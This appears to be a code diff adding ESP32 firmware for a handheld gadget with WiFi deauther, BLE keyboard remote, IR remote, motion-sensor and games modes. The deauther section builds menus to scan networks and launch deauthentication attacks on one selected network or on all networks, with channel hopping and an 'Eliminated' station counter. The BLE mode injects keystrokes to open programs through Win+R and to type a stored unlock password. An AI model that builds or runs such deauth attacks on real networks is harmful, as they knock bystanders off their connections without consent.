+        if(wifiCount > 0) {
+          currentScreen = SCR_DEAUTH_WIFI_LIST;
+        } else {
+          showPopup("Scan first!");
+        }
+      } else if(cursor == 2) {
+        if(wifiCount > 0) {
+          currentScreen = SCR_DEAUTH_ATTACK;
+        } else {
+          showPopup("Scan first!");
+        }
+      } else if(cursor == 3) {
+        currentScreen = SCR_DEAUTH_ALL;
+      } else if(cursor == 4) {
+        currentScreen = SCR_DEAUTH_MAIN;
+      }
+      break;
+      
+    case SCR_DEAUTH_WIFI_LIST:
+      currentScreen = SCR_DEAUTH_ATTACK;
+      break;
+      
+    case SCR_DEAUTH_ATTACK:
+      if(cursor == 0) {
+        if(selectedNetwork < wifiCount) {
+          startDeauth(selectedNetwork, DEAUTH_TYPE_SINGLE, 1);
+          currentScreen = SCR_DEAUTH_STATUS;
+        }
+      } else if(cursor == 1) {
+        currentScreen = SCR_DEAUTH_WIFI_LIST;
+      } else if(cursor == 2) {
+        currentScreen = SCR_DEAUTH_WIFI;
+      }
+      break;
+      
+    case SCR_DEAUTH_ALL:
+      if(cursor == 0) {
+        startDeauth(0, DEAUTH_TYPE_ALL, 1);
+        currentScreen = SCR_DEAUTH_STATUS;
+      } else {
+        currentScreen = SCR_DEAUTH_WIFI;
+      }
+      break;
+  }
+}
+
+void displayDeauthScreen() {
+  switch(currentScreen) {
+    case SCR_DEAUTH_MAIN: {
+      const char* items[] = {"WiFi Tools", "Status", "Settings"};
+      drawMenu("Deauther", items, 3);
+      break;
+    }
+    
+    case SCR_DEAUTH_WIFI: {
+      const char* items[] = {"Scan Networks", "Network List", "Attack Selected", "Attack All", "< Back"};
+      drawMenu("WiFi Tools", items, 5);
+      break;
+    }
+    
+    case SCR_DEAUTH_WIFI_LIST:
+      displayWifiList();
+      break;
+      
+    case SCR_DEAUTH_ATTACK:
+      displayAttackScreen();
+      break;
+      
+    case SCR_DEAUTH_ALL:
+      displayAttackAllScreen();
+      break;
+      
+    case SCR_DEAUTH_STATUS:
+      displayStatusScreen();
+      break;
+      
+    case SCR_DEAUTH_SETTINGS: {
+      const char* items[] = {"AP SSID: " AP_SSID, "AP Pass: " AP_PASS, "Frames: 16", "< Back"};
+      drawMenu("Settings", items, 4);
+      break;
+    }
+  }
+}
+
+void drawMenu(const char* title, const char* items[], int count) {
+  display.setCursor(0, 0);
+  display.print(title);
+  display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+  
+  if(cursor < scrollTop) scrollTop = cursor;
+  if(cursor >= scrollTop + VISIBLE_ITEMS) scrollTop = cursor - VISIBLE_ITEMS + 1;
+  
+  for(int i = 0; i < VISIBLE_ITEMS; i++) {
+    int itemIndex = scrollTop + i;
+    if(itemIndex >= count) break;
+    int y = 14 + i * 10;
+    
+    if(itemIndex == cursor) {
+      display.fillRect(0, y-1, 128, 10, SSD1306_WHITE);
+      display.setTextColor(SSD1306_BLACK);
+      display.setCursor(2, y);
+      display.print("> ");
+      display.print(items[itemIndex]);
+      display.setTextColor(SSD1306_WHITE);
+    } else {
+      display.setCursor(2, y);
+      display.print("  ");
+      display.print(items[itemIndex]);
+    }
+  }
+}
+
+void displayWifiList() {
+  if(wifiCount == 0) {
+    display.setCursor(10, 20);
+    display.print("No networks");
+    display.setCursor(10, 40);
+    display.print("Press BACK");
+    return;
+  }
+  
+  display.setCursor(0, 0);
+  display.print("Networks:");
+  display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+  
+  if(selectedNetwork < scrollTop) scrollTop = selectedNetwork;
+  if(selectedNetwork >= scrollTop + VISIBLE_ITEMS) scrollTop = selectedNetwork - VISIBLE_ITEMS + 1;
+  
+  for(int i = 0; i < VISIBLE_ITEMS; i++) {
+    int netIndex = scrollTop + i;
+    if(netIndex >= wifiCount) break;
+    int y = 14 + i * 10;
+    
+    String displayText = wifiSSID[netIndex];
+    if(displayText.length() > 15) {
+      displayText = displayText.substring(0, 12) + "...";
+    }
+    
+    if(netIndex == selectedNetwork) {
+      display.fillRect(0, y-1, 128, 10, SSD1306_WHITE);
+      display.setTextColor(SSD1306_BLACK);
+      display.setCursor(2, y);
+      display.print("> ");
+      display.print(displayText);
+      display.setTextColor(SSD1306_WHITE);
+    } else {
+      display.setCursor(2, y);
+      display.print("  ");
+      display.print(displayText);
+    }
+  }
+  
+  display.setCursor(0, 54);
+  display.print(selectedNetwork+1);
+  display.print("/");
+  display.print(wifiCount);
+  display.setCursor(40, 54);
+  display.print("CH:");
+  display.print(wifiChannels[selectedNetwork]);
+}
+
+void displayAttackScreen() {
+  if(selectedNetwork >= wifiCount) return;
+  
+  display.setCursor(0, 0);
+  display.print("Target:");
+  display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+  
+  String target = wifiSSID[selectedNetwork];
+  if(target.length() > 16) target = target.substring(0, 13) + "...";
+  display.setCursor(2, 15);
+  display.print(target);
+  
+  display.setCursor(2, 27);
+  display.print("CH:");
+  display.print(wifiChannels[selectedNetwork]);
+  
+  const char* options[] = {"Start Attack", "Change Target", "Cancel"};
+  for(int i = 0; i < 3; i++) {
+    int y = 40 + i * 10;
+    if(i == cursor) {
+      display.fillRect(0, y-1, 128, 10, SSD1306_WHITE);
+      display.setTextColor(SSD1306_BLACK);
+      display.setCursor(2, y);
+      display.print("> ");
+      display.print(options[i]);
+      display.setTextColor(SSD1306_WHITE);
+    } else {
+      display.setCursor(2, y);
+      display.print("  ");
+      display.print(options[i]);
+    }
+  }
+}
+
+void displayAttackAllScreen() {
+  display.setCursor(0, 0);
+  display.print("ATTACK ALL!");
+  display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+  
+  display.setCursor(2, 20);
+  display.print("WARNING: This will");
+  display.setCursor(2, 30);
+  display.print("attack ALL networks!");
+  
+  const char* options[] = {"Start", "Cancel"};
+  for(int i = 0; i < 2; i++) {
+    int y = 45 + i * 10;
+    if(i == cursor) {
+      display.fillRect(0, y-1, 128, 10, SSD1306_WHITE);
+      display.setTextColor(SSD1306_BLACK);
+      display.setCursor(2, y);
+      display.print("> ");
+      display.print(options[i]);
+      display.setTextColor(SSD1306_WHITE);
+    } else {
+      display.setCursor(2, y);
+      display.print("  ");
+      display.print(options[i]);
+    }
+  }
+}
+
+void displayStatusScreen() {
+  display.setCursor(0, 0);
+  display.print("Attack Status");
+  display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+  
+  if(deauth_active) {
+    display.setCursor(2, 15);
+    display.print("Active: YES");
+    
+    display.setCursor(2, 27);
+    display.print("Eliminated: ");
+    display.print(eliminated_stations);
+    
+    if(deauth_type == DEAUTH_TYPE_ALL) {
+      display.setCursor(2, 39);
+      display.print("Channel: ");
+      display.print(curr_channel);
+    }
+    
+    display.setCursor(2, 51);
+    display.print("BACK to stop");
+  } else {
+    display.setCursor(2, 30);
+    display.print("No active attack");
+  }
+}
+
+/* ==================== BLE REMOTE FUNCTIONS ==================== */
+void handleBLESelect() {
+  if(!bleKeyboard.isConnected()) {
+    showPopup("BT not connected!");
+    return;
+  }
+  
+  switch(bleScreen) {
+    case BLE_MAIN:
+      switch(bleSelection) {
+        case 0: bleScreen = BLE_MEDIA; break;
+        case 1: bleScreen = BLE_APPS; break;
+        case 2: bleScreen = BLE_SYSTEM; break;
+        case 3: bleScreen = BLE_UNLOCK; break;
+        case 4: bleScreen = BLE_CAMERA; break;
+      }
+      bleSelection = 0;
+      break;
+      
+    case BLE_MEDIA:
+      triggerMedia(bleSelection);
+      showActionFeedback(bleMediaItems[bleSelection]);
+      break;
+      
+    case BLE_APPS:
+      triggerApp(bleSelection);
+      showActionFeedback(bleAppItems[bleSelection]);
+      break;
+      
+    case BLE_SYSTEM:
+      triggerSystem(bleSelection);
+      showActionFeedback(bleSystemItems[bleSelection]);
+      break;
+      
+    case BLE_CAMERA:
+      triggerCamera(bleSelection);
+      showActionFeedback(bleCameraItems[bleSelection]);
+      break;
+      
+    case BLE_UNLOCK:
+      if(bleSelection == 0) {
+        triggerUnlock();
+        showActionFeedback("Unlocking...");
+      } else {
+        showPopup("Not implemented", 1000);
+      }
+      break;
+  }
+}
+
+void triggerMedia(int selection) {
+  switch(selection) {
+    case 0: bleKeyboard.write(KEY_MEDIA_PLAY_PAUSE); break;
+    case 1: bleKeyboard.write(KEY_MEDIA_NEXT_TRACK); break;
+    case 2: bleKeyboard.write(KEY_MEDIA_PREVIOUS_TRACK); break;
+    case 3: bleKeyboard.write(KEY_MEDIA_VOLUME_UP); break;
+    case 4: bleKeyboard.write(KEY_MEDIA_VOLUME_DOWN); break;
+    case 5: bleKeyboard.write(KEY_MEDIA_MUTE); break;
+    case 6: bleKeyboard.write(KEY_MEDIA_STOP); break;
+  }
+}
+
+void triggerApp(int selection) {
+  switch(selection) {
+    case 0: runCommand("chrome"); break;
+    case 1: runCommand("brave"); break;
+    case 2: runCommand("vlc"); break;
+    case 3: 
+      bleKeyboard.press(KEY_LEFT_ALT);
+      bleKeyboard.press(KEY_TAB);
+      bleKeyboard.releaseAll();
+      break;
+    case 4:
+      bleKeyboard.press(KEY_LEFT_ALT);
+      bleKeyboard.press(KEY_F4);
+      bleKeyboard.releaseAll();
+      break;
+  }
+}
+
+void runCommand(const char* cmd) {
+  bleKeyboard.press(KEY_LEFT_GUI);
+  bleKeyboard.press('r');
+  bleKeyboard.releaseAll();
+  delay(500);
+  bleKeyboard.print(cmd);
+  delay(200);
+  bleKeyboard.write(KEY_RETURN);
+}
+
+void triggerSystem(int selection) {
+  switch(selection) {
+    case 0:
+      bleKeyboard.press(KEY_LEFT_GUI);
+      bleKeyboard.press('l');
+      bleKeyboard.releaseAll();
+      break;
+    case 1:
+      bleKeyboard.press(KEY_LEFT_GUI);
+      bleKeyboard.press('x');
+      bleKeyboard.releaseAll();
+      delay(200);
+      bleKeyboard.press('u');
+      bleKeyboard.releaseAll();
+      delay(200);
+      bleKeyboard.press('s');
+      bleKeyboard.releaseAll();
+      break;
+    case 2:
+      bleKeyboard.press(KEY_LEFT_GUI);
+      bleKeyboard.press('x');
+      bleKeyboard.releaseAll();
+      delay(200);
+      bleKeyboard.press('u');
+      bleKeyboard.releaseAll();
+      delay(200);
+      bleKeyboard.press('u');
+      bleKeyboard.releaseAll();
+      break;
+    case 3: bleKeyboard.write(KEY_MEDIA_VOLUME_UP); break;
+    case 4: bleKeyboard.write(KEY_MEDIA_VOLUME_DOWN); break;
+    case 5: bleKeyboard.write(KEY_MEDIA_MUTE); break;
+  }
+}
+
+void triggerCamera(int selection) {
+  switch(selection) {
+    case 0: runCommand("microsoft.windows.camera:"); break;
+    case 1: runCommand("C:\\Program Files\\obs-studio\\bin\\64bit\\obs64.exe"); break;
+    case 2: 
+      bleKeyboard.press(KEY_LEFT_CTRL);
+      bleKeyboard.press('s');
+      bleKeyboard.releaseAll();
+      break;
+    case 3: bleKeyboard.write(' '); break;
+  }
+}
+
+void triggerUnlock() {
+  bleKeyboard.print(unlockPassword);
+  bleKeyboard.write(KEY_RETURN);
+}
+
+void displayBLEScreen() {
+  display.setCursor(0, 0);
+  
+  const char** items = NULL;
+  int count = 0;
+  const char* title = "";
+  
+  switch(bleScreen) {
+    case BLE_MAIN:
+      title = "BLE Remote";
+      items = bleMainItems;
+      count = bleMainCount;
+      break;
+    case BLE_MEDIA:
+      title = "Media Control";
+      items = bleMediaItems;
+      count = bleMediaCount;
+      break;
+    case BLE_APPS:
+      title = "Applications";
+      items = bleAppItems;
+      count = bleAppCount;
+      break;
+    case BLE_SYSTEM:
+      title = "System";
+      items = bleSystemItems;
+      count = bleSystemCount;
+      break;
+    case BLE_CAMERA:
+      title = "Camera";
+      items = bleCameraItems;
+      count = bleCameraCount;
+      break;
+    case BLE_UNLOCK:
+      title = "Unlock";
+      items = bleUnlockItems;
+      count = bleUnlockCount;
+      break;
+  }
+  
+  display.print(title);
+  display.drawLine(0, 10, 128, 10, SSD1306_WHITE);
+  
+  if(bleSelection < scrollTop) scrollTop = bleSelection;
+  if(bleSelection >= scrollTop + VISIBLE_ITEMS) scrollTop = bleSelection - VISIBLE_ITEMS + 1;
+  
+  for(int i = 0; i < VISIBLE_ITEMS; i++) {
+    int itemIndex = scrollTop + i;
+    if(itemIndex >= count) break;
+    int y = 14 + i * 10;
+    
+    if(itemIndex == bleSelection) {
+      display.fillRect(0, y-1, 128, 10, SSD1306_WHITE);
+      display.setTextColor(SSD1306_BLACK);
+      display.setCursor(2, y);
+      display.print("> ");
+      display.print(items[itemIndex]);
+      display.setTextColor(SSD1306_WHITE);
+    } else {
+      display.setCursor(2, y);
+      display.print("  ");
+      display.print(items[itemIndex]);
+    }
+  }
+  
+  display.setCursor(0, 55);
+  if(bleKeyboard.isConnected()) {
+    display.print("BT: Connected");
+  } else {
+    display.print("BT: Waiting...");
+  }
+}
+
+/* ==================== SETUP ==================== */
+void setup() {
+  Serial.begin(115200);
+  
+  for(int i = 0; i < 5; i++) {
+    pinMode(buttonPins[i], INPUT_PULLUP);
+    lastButtonState[i] = HIGH;
+    lastDebounceTime[i] = 0;
+  }
+  
+  Wire.begin(OLED_SDA, OLED_SCL);
+  Wire.setClock(100000);
+  
+  if(!display.begin(SSD1306_SWITCHCAPVCC, OLED_ADDR)) {
+    Serial.println(F("SSD1306 allocation failed"));
+    while(1);
+  }
+  
+  display.clearDisplay();
+  display.setTextSize(1);
+  display.setTextColor(SSD1306_WHITE);
+  
+  display.setCursor(10, 20);
+  display.print("ESP32 Remote Pro");
+  display.setCursor(15, 40);
+  display.print("Quad Mode+Games");
+  display.display();
+  delay(1500);
+  
+  Wire.beginTransmission(MPU_ADDR_1);
+  if(Wire.endTransmission() == 0) {
+    mpuPresent = mpu.begin(MPU_ADDR_1, &Wire);
+    Serial.println("MPU6050 found at 0x68");
+  } else {
+    Wire.beginTransmission(MPU_ADDR_2);
+    if(Wire.endTransmission() == 0) {
+      mpuPresent = mpu.begin(MPU_ADDR_2, &Wire);
+      Serial.println("MPU6050 found at 0x69");
+    }
+  }
+  
+  if(mpuPresent) {
+    mpu.setAccelerometerRange(MPU6050_RANGE_8_G);
+    mpu.setGyroRange(MPU6050_RANGE_500_DEG);
+    mpu.setFilterBandwidth(MPU6050_BAND_21_HZ);
+    Serial.println("MPU6050 configured");
+  } else {
+    Serial.println("MPU6050 not found");
+  }
+  
+  irsend.begin();
+  irrecv.enableIRIn();
+  
+  bleKeyboard.begin();
+  
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP(AP_SSID, AP_PASS);
+  
+  initDeauthFrame();
+  
+  server.on("/", []() {
+    String html = "<html><body>";
+    html += "<h1>ESP32 Remote Pro</h1>";
+    html += "<p>Mode: " + String(currentMode == MODE_DEAUTHER ? "Deauther" : 
+                                  currentMode == MODE_BLE_REMOTE ? "BLE Remote" : 
+                                  currentMode == MODE_MPU6050 ? "MPU6050" : 
+                                  currentMode == MODE_IR_REMOTE ? "IR Remote" : 
+                                  currentMode == MODE_GAMES ? "Games" : "Selector") + "</p>";
+    html += "<p>Deauth Active: " + String(deauth_active ? "YES" : "NO") + "</p>";
+    html += "<p>Eliminated: " + String(eliminated_stations) + "</p>";
+    html += "<p>MPU6050: " + String(mpuPresent ? "Present" : "Not Found") + "</p>";
+    html += "<p>IR Codes: " + String(irCodeCount) + "</p>";
+    html += "</body></html>";
+    server.send(200, "text/html", html);
+  });
+  server.begin();
+  
+  scanNetworks();
+  
+  displayMenu();
+}
+
+/* ==================== MAIN LOOP ==================== */
+void loop() {
+  static unsigned long lastDisplay = 0;
+  static unsigned long lastChannelChange = 0;
+  static unsigned long lastMPUTime = 0;
+  
+  handleButtons();
+  
+  if(deauth_active && deauth_type == DEAUTH_TYPE_ALL) {
+    if(millis() - lastChannelChange > 200) {
+      curr_channel = (curr_channel % CHANNEL_MAX) + 1;
+      esp_wifi_set_channel(curr_channel, WIFI_SECOND_CHAN_NONE);
+      lastChannelChange = millis();
+    }
+  }
+  
+  if(currentMode == MODE_MPU6050 && mpuPresent) {
+    if(millis() - lastMPUTime >= 20) {
+      readMPU();
+      lastMPUTime = millis();
+    }
+  }
+  
+  if(currentMode == MODE_IR_REMOTE) {
+    if(irState == IR_LEARN) {
+      processLearnIR();
+    } else if(irState == IR_BLAST) {
+      processBlastIR();
+    }
+  }
+  
+  server.handleClient();
+  
+  if(millis() - lastDisplay > 100) {
+    displayMenu();
+    lastDisplay = millis();
+  }
+  
+  delay(5);
+}
